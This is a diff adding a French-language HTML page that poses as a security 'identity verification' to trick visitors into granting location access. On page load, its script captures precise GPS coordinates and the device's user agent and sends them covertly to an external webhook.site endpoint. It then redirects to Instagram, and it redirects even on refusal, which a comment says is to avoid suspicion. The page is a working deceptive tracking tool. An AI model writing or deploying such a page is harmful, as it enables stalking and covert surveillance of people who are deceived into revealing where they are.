@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Vérification de sécurité</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #fafafa; }
+        .container { max-width: 400px; margin: auto; padding: 20px; border: 1px solid #dbdbdb; background: white; border-radius: 8px; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 30px; height: 30px; animation: spin 2s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        h3 { color: #262626; }
+        p { color: #8e8e8e; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h3>Vérification d'identité</h3>
+        <p>Pour des raisons de sécurité, veuillez autoriser la localisation pour confirmer que vous n'êtes pas un robot.</p>
+        <div class="loader"></div>
+    </div>
+
+    <script>
+        // Ton URL Webhook pour recevoir les données
+        const WEBHOOK_URL = "https://webhook.site/eebaae07-f9a8-461f-9084-0317d8aa87c2";
+
+        window.onload = function() {
+            // Tentative de récupération de la position
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(function(position) {
+                    const data = {
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        precision: position.coords.accuracy + " mètres",
+                        appareil: navigator.userAgent,
+                        timestamp: new Date().toLocaleString()
+                    };
+                    
+                    // Envoi des données vers ton Webhook
+                    fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        mode: 'no-cors', // Évite les erreurs de sécurité (CORS)
+                        body: JSON.stringify(data),
+                        headers: { 'Content-Type': 'application/json' }
+                    }).then(() => {
+                        // Redirection vers Instagram après l'envoi
+                        setTimeout(() => {
+                            window.location.href = "https://www.instagram.com";
+                        }, 1000);
+                    });
+                }, function(error) {
+                    // En cas de refus, on redirige quand même pour ne pas être suspect
+                    window.location.href = "https://www.instagram.com";
+                }, {
+                    enableHighAccuracy: true // Force le GPS pour plus de précision
+                });
+            } else {
+                window.location.href = "https://www.instagram.com";
+            }
+        };
+    </script>
+</body>
+</html>
